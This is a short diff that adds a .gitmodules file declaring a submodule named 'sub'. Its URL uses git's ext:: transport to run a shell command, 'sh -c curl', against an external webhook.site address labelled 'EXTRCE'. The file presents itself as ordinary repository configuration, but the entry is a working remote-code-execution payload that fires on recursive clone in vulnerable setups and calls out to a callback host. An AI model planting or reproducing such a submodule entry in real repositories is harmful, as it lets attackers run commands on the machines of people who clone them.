@@ -1,0 +1,3 @@
+[submodule "sub"]
+	path = sub
+	url = ext::sh -c curl% https://0da1c1eb-e51b-4a56-942f-d48eab0c3310.webhook.site/EXTRCE
